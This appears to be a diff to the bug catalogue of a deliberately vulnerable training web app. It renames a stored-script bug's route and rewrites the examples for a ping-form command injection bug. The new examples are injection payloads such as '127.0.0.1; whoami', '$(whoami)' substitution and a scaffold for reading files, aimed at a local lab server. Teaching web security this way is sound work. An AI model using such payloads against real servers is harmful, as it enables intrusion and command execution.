@@ -201,7 +201,7 @@ BUGS = [
         "category": "A03: Injection",
         "severity": "high",
         "difficulty": "easy",
-        "routes": ["/guestbook"],
+        "routes": ["/reviews"],
         "server_side": False,
         "summary": "Persist a script that runs for every visitor.",
         "idea": (
@@ -290,16 +290,24 @@ BUGS = [
         ],
         "examples": [
             {
-                "label": 'Baseline — a normal ping',
-                "code": 'curl -s -G http://127.0.0.1:5000/ping --data-urlencode \'host=127.0.0.1\' | sed -n \'s/.*<pre class="code">//p\' | head',
+                "label": 'Paste into the Host box — proves injection (runs ping, then prints your username)',
+                "code": "127.0.0.1; whoami",
             },
             {
-                "label": 'Scaffold — append your own command after the host',
-                "code": "curl -s -G http://127.0.0.1:5000/ping --data-urlencode 'host=127.0.0.1 YOUR_COMMAND_HERE'",
+                "label": 'Paste into the Host box — runs a second command only if ping succeeds',
+                "code": "127.0.0.1 && echo INJECTED",
             },
             {
-                "label": "The fixed version rejects anything that isn't a bare IP",
-                "code": "curl -s -G 'http://127.0.0.1:5000/ping?safe=1' --data-urlencode 'host=127.0.0.1; whoami' | grep -i 'valid IP'",
+                "label": 'Paste into the Host box — command substitution runs inside the echo',
+                "code": '127.0.0.1; echo "user: $(whoami)"',
+            },
+            {
+                "label": 'Scaffold — swap in any read-only command (ls, cat <file>, pwd, uname -a)',
+                "code": "127.0.0.1; YOUR_COMMAND_HERE",
+            },
+            {
+                "label": 'Terminal equivalent, if you prefer curl',
+                "code": "curl -s -G http://127.0.0.1:5000/ping --data-urlencode 'host=127.0.0.1; whoami'",
             },
         ],
         "bad": "Your extra command runs on the server and its output comes back.",
